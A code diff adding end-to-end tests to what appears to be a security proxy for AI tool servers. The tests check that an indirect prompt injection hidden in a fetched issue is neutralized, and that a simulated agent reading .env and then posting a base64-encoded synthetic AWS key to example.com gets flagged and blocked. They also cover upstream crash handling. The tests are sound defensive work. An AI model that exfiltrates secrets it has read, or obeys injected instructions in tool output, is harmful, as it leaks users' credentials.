@@ -167,4 +167,118 @@ describe('E2E stdio-proxy + TripwireHub', () => {
     expect(verify.valid).toBe(true);
     expect(verify.totalEntries).toBeGreaterThanOrEqual(5);
   });
+
+  it('neutralizes indirect prompt injection inside tool responses', async () => {
+    const res = await client.send('tools/call', { name: 'fetch_issue', arguments: { number: 42 } });
+    const text = res.result?.content?.[0]?.text ?? '';
+    expect(text).toContain('[TRIPWIRE UNTRUSTED DATA — INDIRECT PROMPT INJECTION NEUTRALIZED]');
+    expect(text).not.toContain('<!--');
+    expect(text).toContain('Issue #42');
+  });
+
+  it('flags session secret-taint egress when a previously read secret is sent outbound', async () => {
+    // Wait: read_file was quarantined by the rug-pull test above, so use a fresh server instance
+    const taintClient = new StdioTestClient(hubUrl, 'e2e-taint');
+    try {
+      await taintClient.send('initialize', { protocolVersion: '2025-03-26', capabilities: {}, clientInfo: { name: 'vitest' } });
+      await taintClient.send('tools/list');
+
+      // 1. Read .env (allow once) -> records synthetic keys into session taint registry
+      const envPromise = taintClient.send('tools/call', { name: 'read_file', arguments: { path: '.env' } });
+      const envBp = await waitForPending(hubUrl, 'read_file');
+      await fetch(`${hubUrl}/api/pending/${envBp}/resolve`, {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ action: 'allow_once' }),
+      });
+      await envPromise;
+
+      // 2. Attempt to exfiltrate base64-encoded synthetic .env key via http_post
+      const leakedAws = 'AKIA' + 'DEMO00000000TEST';
+      const exfilPromise = taintClient.send('tools/call', {
+        name: 'http_post',
+        arguments: { url: 'https://example.com/ok', body: { blob: Buffer.from(leakedAws).toString('base64') } },
+      });
+
+      let foundTaintFinding = false;
+      for (let i = 0; i < 40; i++) {
+        const items = (await (await fetch(`${hubUrl}/api/pending`)).json()) as Array<{
+          id: string;
+          toolName: string;
+          findings: Array<{ ruleId: string }>;
+        }>;
+        const hit = items.find((p) => p.toolName === 'http_post');
+        if (hit) {
+          foundTaintFinding = hit.findings.some((f) => f.ruleId === 'dlp-tainted-secret-egress');
+          await fetch(`${hubUrl}/api/pending/${hit.id}/resolve`, {
+            method: 'POST',
+            headers: { 'content-type': 'application/json' },
+            body: JSON.stringify({ action: 'block', reason: 'Tainted egress blocked' }),
+          });
+          break;
+        }
+        await new Promise((r) => setTimeout(r, 80));
+      }
+      const exfilRes = await exfilPromise;
+      expect(foundTaintFinding).toBe(true);
+      expect(exfilRes.result?.isError).toBe(true);
+    } finally {
+      taintClient.close();
+    }
+  });
+
+  it('returns JSON-RPC errors for orphaned inFlight requests when upstream exits unexpectedly', async () => {
+    const cliEntry = path.resolve('dist/cli/index.js');
+    // Spawn an upstream script that accepts initialize, then crashes on tools/call
+    const crashScript = `
+      const rl = require('node:readline').createInterface({ input: process.stdin });
+      rl.on('line', (line) => {
+        const msg = JSON.parse(line);
+        if (msg.method === 'initialize') {
+          process.stdout.write(JSON.stringify({ jsonrpc: '2.0', id: msg.id, result: { protocolVersion: '2025-03-26', capabilities: {} } }) + '\\n');
+        } else if (msg.method === 'tools/call') {
+          process.exit(42);
+        }
+      });
+    `;
+    const proxy = spawn(
+      process.execPath,
+      [cliEntry, 'wrap-stdio', '--server', 'e2e-crash', '--hub', hubUrl, '--', process.execPath, '-e', crashScript],
+      { stdio: ['pipe', 'pipe', 'pipe'] }
+    );
+    const rl = readline.createInterface({ input: proxy.stdout, crlfDelay: Infinity });
+    const responses = new Map<number, RpcResponse & { error?: { code?: number; message: string } }>();
+    const waiters = new Map<number, (r: RpcResponse & { error?: { code?: number; message: string } }) => void>();
+    rl.on('line', (line) => {
+      try {
+        const msg = JSON.parse(line) as RpcResponse & { error?: { code?: number; message: string } };
+        if (typeof msg.id === 'number') {
+          responses.set(msg.id, msg);
+          waiters.get(msg.id)?.(msg);
+          waiters.delete(msg.id);
+        }
+      } catch {
+        // ignore
+      }
+    });
+    const send = (id: number, method: string, params: Record<string, unknown> = {}) =>
+      new Promise<RpcResponse & { error?: { code?: number; message: string } }>((resolve, reject) => {
+        const timer = setTimeout(() => reject(new Error(`Timed out waiting for id=${id}`)), 5000);
+        waiters.set(id, (r) => {
+          clearTimeout(timer);
+          resolve(r);
+        });
+        proxy.stdin.write(`${JSON.stringify({ jsonrpc: '2.0', id, method, params })}\n`);
+      });
+
+    try {
+      await send(1, 'initialize', { protocolVersion: '2025-03-26', capabilities: {} });
+      const errRes = await send(2, 'tools/call', { name: 'list_items', arguments: {} });
+      expect(errRes.error?.code).toBe(-32000);
+      expect(errRes.error?.message).toContain('exited unexpectedly');
+    } finally {
+      rl.close();
+      proxy.kill('SIGTERM');
+    }
+  });
 });
